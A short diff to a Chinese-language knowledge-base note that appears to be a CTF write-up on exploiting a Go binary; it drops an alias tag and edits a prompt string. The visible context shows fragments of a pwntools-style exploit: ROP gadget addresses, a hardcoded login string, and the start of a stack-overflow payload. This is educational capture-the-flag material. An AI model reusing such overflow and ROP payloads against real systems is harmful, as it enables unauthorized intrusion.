@@ -36,7 +36,6 @@ kb_aliases:
 - Go defer 利用
 - Go 调用约定
 - syscall gadget Go
-- 2025pctf
 ---
 
 ## 一句话结论
@@ -85,7 +84,7 @@ pop_rax = 0x40d9e6
 syscall = 0x40328c
 bss = 0x59FE70
 
-io.sendlineafter(b'ciscnshell$ ', b'cert nAcDsMicN S33UAga1n@#!')
+io.sendlineafter(b'shell$ ', b'cert nAcDsMicN S33UAga1n@#!')
 
 payload  = b'echo ' + b'a' * 0x100 + b'a' * 0x104
 payload += b'+' * 8                      # 跳过不应覆盖的栈位置
